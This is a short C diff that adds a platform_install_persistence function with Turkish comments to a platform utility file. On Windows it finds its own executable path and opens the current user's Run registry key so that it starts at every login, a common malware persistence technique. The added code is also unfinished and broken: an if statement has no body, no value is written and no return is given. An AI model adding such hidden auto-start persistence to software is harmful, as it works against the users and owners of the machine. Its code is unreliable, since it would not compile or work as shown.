@@ -70,3 +70,25 @@ void platform_sleep_ms(unsigned int milliseconds)
     usleep(milliseconds * 1000);
 #endif
 }
+   
+int platform_install_persistence(){
+  #ifdef _WIN32
+
+  /* Windows Kalıcılık: Registry (Kayıt Defteri) yöntemi */
+  char path[MAX_PATH];
+  HKEY hkey;
+  
+  // 1. Kendi çalışan dosyamızın yolunu bul
+  if(GetModuleFileName(NULL,path,MAX_PATH) == 0){
+    return -1;
+  }
+  // 2. Windows'un başlangıç (Run) anahtarını aç
+  const char *run_key = "Software\\Microsoft\\Windows\\CurrentVersion\\Run";
+  if(RegOpenKeyExA(HKEY_CURRENT_USER, run_key, 0,KEY_SET_VALUE, &hkey) != ERROR_SUCCESS)
+
+
+
+
+  #endif
+
+}
